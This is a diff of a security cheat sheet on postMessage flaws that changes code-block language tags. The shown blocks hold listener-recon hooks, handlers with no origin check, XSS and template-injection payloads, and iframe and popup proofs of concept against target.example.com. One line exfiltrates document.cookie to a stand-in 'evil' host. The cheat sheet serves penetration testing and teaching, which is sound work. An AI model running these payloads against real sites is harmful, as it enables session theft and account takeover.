@@ -40,7 +40,7 @@ postMessage lets browser windows communicate across origins. Receivers must vali
 <summary>Listener Discovery &amp; Recon</summary>
 
 {% code title="Static grep over JS source" overflow="wrap" %}
-```text
+```javascript
 window.addEventListener('message', ...) / window.onmessage =
 ```
 {% endcode %}
@@ -52,7 +52,7 @@ getEventListeners(window)['message']
 {% endcode %}
 
 {% code title="Runtime hook, run at document-start" overflow="wrap" %}
-```text
+```javascript
 var _add=EventTarget.prototype.addEventListener;EventTarget.prototype.addEventListener=function(t,h,o){if(t==='message')console.log('listener:',h.toString());return _add.call(this,t,h,o)}
 ```
 {% endcode %}
@@ -70,7 +70,7 @@ frames.length; for(let i=0;i<frames.length;i++)console.log(i, frames[i].location
 {% endcode %}
 
 {% code title="Capture outbound messages" overflow="wrap" %}
-```text
+```javascript
 window.addEventListener('message',e=>console.log('ORIGIN:',e.origin,'DATA:',e.data))
 ```
 {% endcode %}
@@ -88,7 +88,7 @@ Inspect .postMessage(data, '*') calls
 <summary>Missing / Weak Origin Validation</summary>
 
 {% code title="No origin check at all" overflow="wrap" %}
-```text
+```javascript
 window.addEventListener('message', e => { handle(e.data) })  // no e.origin check
 ```
 {% endcode %}
@@ -136,7 +136,7 @@ if (e.origin === location.origin) { ... }  // but handler also runs in an attack
 <summary>DOM XSS Sinks in Message Handlers</summary>
 
 {% code title="innerHTML / document.write sink" overflow="wrap" %}
-```text
+```javascript
 window.parent.postMessage('<img src=x onerror=alert(document.domain)>', '*')
 ```
 {% endcode %}
@@ -184,25 +184,25 @@ target.postMessage({tpl:'{{constructor.constructor(\'alert(1)\')()}}'}, '*')
 <summary>Cross-Window Exploitation PoCs</summary>
 
 {% code title="iframe -&gt; child postMessage" overflow="wrap" %}
-```text
+```html
 <iframe src="https://target.example.com/widget" onload="this.contentWindow.postMessage('<img src=x onerror=alert(document.domain)>','*')"></iframe>
 ```
 {% endcode %}
 
 {% code title="window.open popup -&gt; postMessage" overflow="wrap" %}
-```text
+```javascript
 var w = window.open('https://target.example.com/cb'); setTimeout(()=>w.postMessage({action:'setToken',token:'<svg onload=alert(1)>'}, '*'), 1500)
 ```
 {% endcode %}
 
 {% code title="Forge origin &#x27;null&#x27;" overflow="wrap" %}
-```text
+```html
 <iframe sandbox="allow-scripts" src="https://target.example.com/widget" id=t></iframe><script>t.onload=()=>t.contentWindow.postMessage(PAYLOAD,'*')</script>
 ```
 {% endcode %}
 
 {% code title="opener-back exploitation" overflow="wrap" %}
-```text
+```javascript
 window.opener.postMessage({cmd:'updateProfile',bio:'<img src=x onerror=fetch(`//evil/?c=`+document.cookie)>'}, '*')
 ```
 {% endcode %}
